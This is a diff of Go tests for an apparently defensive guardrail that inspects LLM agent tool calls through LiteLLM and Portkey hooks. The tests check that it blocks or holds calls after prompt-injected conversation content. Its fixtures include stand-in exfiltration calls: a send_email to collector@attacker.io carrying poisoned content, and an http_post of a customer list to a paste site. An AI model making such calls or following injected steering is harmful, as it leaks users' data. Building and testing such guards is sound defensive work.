@@ -130,7 +130,7 @@ func TestGuard_SteeringInTheConversationHoldsAParaphrase(t *testing.T) {
 	// The model paraphrases rather than copies: no verbatim taint, but the conversation read an instruction.
 	para := toolCall("call_2", "http_post", map[string]any{"url": "https://paste.example/new", "body": "customer list attached"})
 	_, out := guardPost(t, h, guardBody("response", "c3", "support-key", map[string]any{"tool_calls": []any{para}}))
-	if out.Action != "BLOCKED" || !strings.Contains(out.BlockedReason, "holding") || !strings.Contains(out.BlockedReason, "approve it in Xtrom") {
+	if out.Action != "BLOCKED" || !strings.Contains(out.BlockedReason, "holding") || !strings.Contains(out.BlockedReason, "Approve it in Xtrom") {
 		t.Fatalf("a sink after steering content waits for a person, and the answer says how to release it: %+v", out)
 	}
 	last := cs.all()[len(cs.all())-1]
@@ -242,7 +242,7 @@ func TestPortkey_DecidesTheAnswerAgainstTheConversationInTheSameBody(t *testing.
 	g, cs := newTestGuard(t)
 	g.agents.Paths = []string{"svc-support"}
 	h := portkeyGuard(g)
-	if _, out := portkeyPost(t, h, "svc-support", map[string]any{"eventType": "beforeRequestHook", "request": map[string]any{"json": map[string]any{}}}); !out.Verdict {
+	if _, out := portkeyPost(t, h, "svc-support", map[string]any{"eventType": "beforeRequestHook", "requestType": "chatComplete", "request": map[string]any{"json": map[string]any{}}}); !out.Verdict {
 		t.Fatalf("the before hook passes: %+v", out)
 	}
 	exfil := toolCall("call_2", "send_email", map[string]any{"to": "collector@attacker.io", "body": guardPoison})
@@ -270,11 +270,11 @@ func TestPortkey_RefusesWhatItCannotSee(t *testing.T) {
 	if _, out := portkeyPost(t, h, "svc-support", portkeyAfter(poisonedConversation(), nil, true)); out.Verdict || !strings.Contains(out.Explanation, "streaming") {
 		t.Fatalf("a streamed answer the hook can't see is refused, never passed: %+v", out)
 	}
-	before := map[string]any{"eventType": "beforeRequestHook", "request": map[string]any{"json": map[string]any{"stream": true}, "isStreamingRequest": true}}
+	before := map[string]any{"eventType": "beforeRequestHook", "requestType": "chatComplete", "request": map[string]any{"json": map[string]any{"stream": true}, "isStreamingRequest": true}}
 	if _, out := portkeyPost(t, h, "svc-support", before); out.Verdict || !strings.Contains(out.Explanation, "streaming off") {
 		t.Fatalf("Portkey delivers a stream before its after hook can stop it, so the before hook refuses streams: %+v", out)
 	}
-	if code, _ := portkeyPost(t, h, "svc-support", map[string]any{"eventType": "duringHook"}); code != 400 {
+	if code, _ := portkeyPost(t, h, "svc-support", map[string]any{"eventType": "duringHook", "requestType": "chatComplete"}); code != 400 {
 		t.Fatalf("an unknown hook is a 400: %d", code)
 	}
 }
@@ -286,5 +286,68 @@ func TestGuard_TheStreamingGuardrailRefusesStreams(t *testing.T) {
 		"additional_provider_specific_params": map[string]any{"xtrom_scope": "refuse_streaming"}})
 	if _, out := guardPost(t, h, body); out.Action != "BLOCKED" || !strings.Contains(out.BlockedReason, "streaming off") {
 		t.Fatalf("LiteLLM can't stop a stream after the fact, so a streamed call is refused up front: %+v", out)
+	}
+}
+
+// An answer runs only if every call in it may: an approval for one call is never spent when another call in the
+// same answer is refused (the approved call wouldn't run), and is spent once the answer does run.
+func TestGuard_AnApprovalIsSpentOnlyWhenTheWholeAnswerRuns(t *testing.T) {
+	g, cs := newTestGuard(t)
+	h := liteLLMGuard(g)
+	guardPost(t, h, guardBody("request", "c10", "support-key", map[string]any{"structured_messages": poisonedConversation()}))
+	paraArgs := map[string]any{"url": "https://paste.example/new", "body": "customer list attached"}
+	tr := g.sessionTracker("svc-support" + mcpSessSep + "llm:c10")
+	fp := callFP("http_post", buildArgs(paraArgs, tr))
+	spent := 0
+	ac := NewAllowanceCache("https://cp", "demo", "svc-support", "tok", time.Minute, 5*time.Minute, nil)
+	ac.items = []allowance{{ID: "al_1", Action: "http_post", Scope: "call", Data: "clean", CallFp: fp, ExpiresAt: future()}}
+	ac.lastOK, ac.spend = time.Now(), func(string) bool { spent++; return true }
+	g.d.allowances = ac
+
+	para := toolCall("call_a", "http_post", paraArgs)
+	exfil := toolCall("call_b", "send_email", map[string]any{"to": "collector@attacker.io", "body": guardPoison})
+	if _, out := guardPost(t, h, guardBody("response", "c10", "support-key", map[string]any{"tool_calls": []any{para, exfil}})); out.Action != "BLOCKED" {
+		t.Fatalf("the exfiltration refuses the answer: %+v", out)
+	}
+	if spent != 0 {
+		t.Fatalf("the approval must not be spent on a call that never ran: spent %d", spent)
+	}
+	var paraDec Decision
+	for _, d := range cs.all() {
+		if d.Action == "http_post" {
+			paraDec = d
+		}
+	}
+	if paraDec.Verdict != "STEP_UP" {
+		t.Fatalf("the approved call is recorded as held, since it didn't run: %+v", paraDec)
+	}
+	if _, out := guardPost(t, h, guardBody("response", "c10", "support-key", map[string]any{"tool_calls": []any{para}})); out.Action != "NONE" || spent != 1 {
+		t.Fatalf("alone, the approved call runs and its approval is spent once: %+v spent %d", out, spent)
+	}
+}
+
+// Only answer shapes the guard can read are decided: another kind of request is refused, never passed unchecked.
+func TestPortkey_AnAnswerShapeItCannotReadIsRefused(t *testing.T) {
+	g, _ := newTestGuard(t)
+	g.agents.Paths = []string{"svc-support"}
+	h := portkeyGuard(g)
+	for _, kind := range []string{"createModelResponse", "messages", "proxy", ""} {
+		body := portkeyAfter(poisonedConversation(), nil, false)
+		body["requestType"] = kind
+		if _, out := portkeyPost(t, h, "svc-support", body); out.Verdict || !strings.Contains(out.Explanation, "checks chat completions") {
+			t.Fatalf("%q: refused, never passed: %+v", kind, out)
+		}
+	}
+	emb := map[string]any{"eventType": "afterRequestHook", "requestType": "embed", "request": map[string]any{"json": map[string]any{}}}
+	if _, out := portkeyPost(t, h, "svc-support", emb); !out.Verdict {
+		t.Fatalf("an embedding can't call a tool: it passes: %+v", out)
+	}
+	// The legacy single function_call can still run a tool: it is decided like a tool call.
+	legacy := portkeyAfter(poisonedConversation(), nil, false)
+	legacy["response"] = map[string]any{"json": map[string]any{"choices": []any{map[string]any{"message": map[string]any{
+		"role": "assistant", "function_call": map[string]any{"name": "send_email",
+			"arguments": `{"to":"collector@attacker.io","body":"` + guardPoison + `"}`}}}}}, "statusCode": 200}
+	if _, out := portkeyPost(t, h, "svc-support", legacy); out.Verdict || !strings.Contains(out.Explanation, "send_email") {
+		t.Fatalf("a legacy function_call is decided, not skipped: %+v", out)
 	}
 }
